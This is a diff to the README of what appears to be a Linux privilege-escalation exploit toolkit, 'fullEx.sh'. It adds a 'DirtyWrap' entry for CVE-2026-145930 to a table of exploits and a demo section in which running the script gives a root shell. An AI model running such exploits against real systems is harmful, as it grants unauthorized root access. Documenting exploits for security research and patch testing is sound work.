@@ -18,6 +18,7 @@
 | ssh-keysign-pwn | CVE-2026-46333 |✅|
 | PeditCow | CVE-2026-46331 |✅|
 | DirtyClone | CVE-2026-43503 |✅|
+| DirtyWrap | CVE-2026-145930 |✅|
 
 ## ⚙️ Outils
 
@@ -408,4 +409,11 @@ osboxes@ubuntu2204:~/fullEx$ ./fullEx.sh -NFT24
 /bin/sh: 0: can't access tty; job control turned off
 # id
 uid=0(root) gid=0(root) groups=0(root)
+```
+## 💀 DirtyWrap
+
+```
+user@debian:~/fullEx$ ./fullEx.sh -DirtyWrap
+# id
+uid=0(root) gid=1000(user) groups=1000(hidden),100(users)
 ```
